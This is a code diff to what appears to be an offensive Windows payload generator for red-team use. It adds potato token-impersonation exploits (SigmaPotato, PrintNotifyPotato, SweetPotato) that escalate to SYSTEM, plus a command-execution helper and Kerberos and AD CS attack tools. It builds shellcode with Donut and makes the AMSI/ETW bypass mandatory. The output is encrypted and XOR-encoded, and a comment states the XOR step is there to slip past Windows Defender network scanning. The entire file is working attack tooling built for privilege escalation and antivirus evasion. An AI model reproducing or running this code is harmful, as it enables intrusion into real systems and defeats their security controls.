@@ -38,6 +38,11 @@ def _pot_paths(name):
 
 # Tool definitions: name → (search paths, default params, description)
 TOOLS = {
+    "Command": {
+        "paths": _win_paths("commandexec.exe"),
+        "default_params": "--shell cmd --command whoami",
+        "desc": "Killshot runner-backed command execution with stdout/stderr capture",
+    },
     "Rubeus": {
         "paths": [
             "{script_dir}/tools/windows/Rubeus.exe",
@@ -56,7 +61,7 @@ TOOLS = {
     },
     "Certify": {
         "paths": _win_paths("Certify.exe"),
-        "default_params": "find /vulnerable",
+        "default_params": "enum-templates",
         "desc": "AD CS enumeration",
     },
     "Seatbelt": {
@@ -168,6 +173,25 @@ TOOLS = {
 }
 
 
+def _build_builtin_commandexec(script_dir):
+    """Build the dependency-free .NET command helper from vendored source."""
+    source_dir = os.path.join(script_dir, "tools", "builtin", "commandexec")
+    output = os.path.join(script_dir, "tools", "windows", "commandexec.exe")
+    source = os.path.join(source_dir, "CommandExec.cs")
+    if not os.path.isfile(source):
+        return None
+    os.makedirs(os.path.dirname(output), exist_ok=True)
+    result = subprocess.run(
+        ["mcs", "-optimize+", "-platform:x64", f"-out:{output}", source],
+        capture_output=True, text=True,
+    )
+    if result.returncode:
+        detail = (result.stderr or result.stdout).strip()
+        print(f"[-] Command helper build failed: {detail}", file=sys.stderr)
+        return None
+    return output
+
+
 def find_tool(name, script_dir):
     info = TOOLS.get(name)
     if not info:
@@ -176,10 +200,24 @@ def find_tool(name, script_dir):
         p = p.format(script_dir=script_dir)
         if os.path.isfile(p):
             return p
+    if name == "Command":
+        return _build_builtin_commandexec(script_dir)
     return None
 
 
 POTATOES = {
+    "SigmaPotato": {
+        "paths": _pot_paths("SigmaPotato.exe"),
+        "cmd_template": '"{cmd}"',
+        "desc": "GodPotato-derived token impersonation with in-memory .NET support | Win8-11, Server 2012-2022",
+        "requires": "SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege",
+    },
+    "PrintNotifyPotato": {
+        "paths": _pot_paths("PrintNotifyPotato.exe"),
+        "cmd_template": '"{cmd}"',
+        "desc": "PrintNotify COM token impersonation | Win10/11, Server 2012-2022",
+        "requires": "SeImpersonatePrivilege",
+    },
     "GodPotato": {
         "paths": _pot_paths("GodPotato.exe"),
         "cmd_template": '-cmd "{cmd}"',
@@ -200,7 +238,7 @@ POTATOES = {
     },
     "SweetPotato": {
         "paths": _pot_paths("SweetPotato.exe"),
-        "cmd_template": '-e EfsPotato -p "cmd.exe" -a "/c {cmd}"',
+        "cmd_template": '-e EfsRpc -p "C:\\Windows\\System32\\cmd.exe" -a "/d /c {cmd}"',
         "desc": "Multi-technique (EfsPotato+PrintSpoofer) → SYSTEM | Win10, Server 2016-2022",
         "requires": "SeImpersonatePrivilege",
     },
@@ -293,7 +331,15 @@ def generate(tool_name, params, output_path, script_dir, exe_path=None):
     donut_code = f"""
 import donut, os, tempfile
 os.chdir(tempfile.gettempdir())
-sc = donut.create(file={json.dumps(tool_path)}, arch=2, params={json.dumps(params)}, exit_opt=2)
+sc = donut.create(
+    file={json.dumps(tool_path)},
+    arch=2,
+    params={json.dumps(params or '')},
+    # Donut: 1=none, 2=abort if AMSI/WLDP/ETW bypass fails, 3=continue.
+    # Fail closed so a blocked bypass is not mistaken for successful execution.
+    bypass=2,
+    exit_opt=2,
+)
 if sc:
     with open({json.dumps(tmp_path)}, 'wb') as f:
         f.write(sc)
@@ -333,6 +379,7 @@ else:
     b64_data = base64.b64encode(sc_encrypted)
     with open(output_path, 'wb') as f:
         f.write(b64_data)
+    os.chmod(output_path, 0o600)
 
     # Also write XOR-0x5A encoded .dat file for safe HTTP transfer.
     # Windows Defender's network protection flags raw PE/shellcode bytes in transit;
@@ -341,6 +388,7 @@ else:
     xor_data = bytes(b ^ 0x5A for b in b64_data)
     with open(dat_path, 'wb') as f:
         f.write(xor_data)
+    os.chmod(dat_path, 0o600)
 
     print(f"[+] Generated: {output_path} ({len(b64_data)} bytes)")
     print(f"[+] XOR dat:   {dat_path} ({len(xor_data)} bytes)")
@@ -398,7 +446,7 @@ Examples:
 
     # Output / misc
     parser.add_argument('--output', '-o', default=None, help='Output .enc file path')
-    parser.add_argument('--script-dir', '-s', default='.', help='Script directory')
+    parser.add_argument('--script-dir', '-s', default=None, help='Script directory')
     parser.add_argument('--list', action='store_true', help='List all tools and potatoes')
     parser.add_argument('--list-potatoes', action='store_true', help='List potato exploits')
     parser.add_argument('--all', '-a', action='store_true',
